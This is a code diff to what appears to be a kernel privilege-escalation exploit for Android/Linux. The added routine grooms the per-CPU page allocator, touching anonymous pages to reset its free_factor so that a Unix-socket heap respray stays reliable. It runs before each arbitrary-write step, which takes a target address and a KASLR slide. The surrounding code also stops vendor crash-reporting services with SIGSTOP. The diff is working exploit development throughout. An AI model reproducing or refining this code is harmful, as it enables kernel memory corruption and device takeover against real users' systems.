@@ -930,6 +930,8 @@ static void show_slab(const char *tag) {
 #define MAXT 400
 static int par[MAXT];
 static int ch[MAXT][32];
+struct pcp_ballast;
+
 struct wctx {
   int (*sv)[2];
   unsigned char *pl;
@@ -940,7 +942,10 @@ struct wctx {
   int t0;
   int *child_i;
   int *rc;
+  struct pcp_ballast *pb;
 };
+
+static void pcp_x6_reset(struct pcp_ballast *b, int cpu, const char *tag);
 
 static void rd_file(const char *path, const char *tag) {
   char b[256] = "";
@@ -960,6 +965,7 @@ static int do_wr(struct wctx *c, uint64_t target, uint32_t amt,
   uint64_t opfn = 0;
   long n;
   int n3, cfd;
+  pcp_x6_reset(c->pb, g_cpu, name);
   build_write_page(c->pl + FRAG_OFF, c->hit_va, c->slide, target, amt);
   trace_begin();
   rr = recv(c->sv[c->hit_s][0], c->rb, UDS_LEN, 0);
@@ -1382,6 +1388,20 @@ static size_t pcp_ballast_anon_touch(struct pcp_ballast *b, size_t want) {
   i = end - b->anon_touched;
   b->anon_touched = end;
   return i;
+}
+
+/* close() of a trigger child can free order-0 pages and set pcp->free_factor.
+ * Any order>0 free while free_factor != 0 drains the whole PCP list, breaking
+ * the UDS recv/send order-3 LIFO respray.  Order-0 allocations from the PCP
+ * halve free_factor; 32 fresh anon faults are enough to clear it and also
+ * pull pcp->count down below high. */
+static void pcp_x6_reset(struct pcp_ballast *b, int cpu, const char *tag) {
+  int hi = -1, hi2 = -1;
+  int c0 = zone_pcp_count(cpu, &hi);
+  size_t got = b ? pcp_ballast_anon_touch(b, 32) : 0;
+  int c1 = zone_pcp_count(cpu, &hi2);
+  printf("[x6] pcp-reset %s before=%d after=%d high=%d touched=%zu/%zu\n",
+         tag, c0, c1, hi2, got, b ? b->anon_touched : 0);
 }
 
 static size_t pcp_ballast_pipe_add(struct pcp_ballast *b, int max_new_pipes) {
@@ -1930,6 +1950,7 @@ static int do_r3(int ntrig, int nch, int ndgram) {
             continue;
           }
         }
+        pcp_x6_reset(pb, g_cpu, ws[wi].name);
         build_write_page(pl + FRAG_OFF, hit_va, slide, target, ws[wi].amt);
         trace_begin();
         rr = recv(sv[hit_s][0], rb, UDS_LEN, 0);
@@ -2012,6 +2033,7 @@ static int do_r3(int ntrig, int nch, int ndgram) {
         wc.t0 = t0;
         wc.child_i = &child_i;
         wc.rc = &rc;
+        wc.pb = pb;
         sig_named("aee_aed", SIGSTOP, "stop aee");
         sig_named("bspservice", SIGSTOP, "stop bsp");
 
@@ -2277,6 +2299,7 @@ static int do_r3(int ntrig, int nch, int ndgram) {
       }
       /* cleanup: respray a zero page so any later child close is a no-op */
       {
+        pcp_x6_reset(pb, g_cpu, "cleanup");
         memset(pl + FRAG_OFF, 0, PAGE_LEN);
         trace_begin();
         recv(sv[hit_s][0], rb, UDS_LEN, 0);
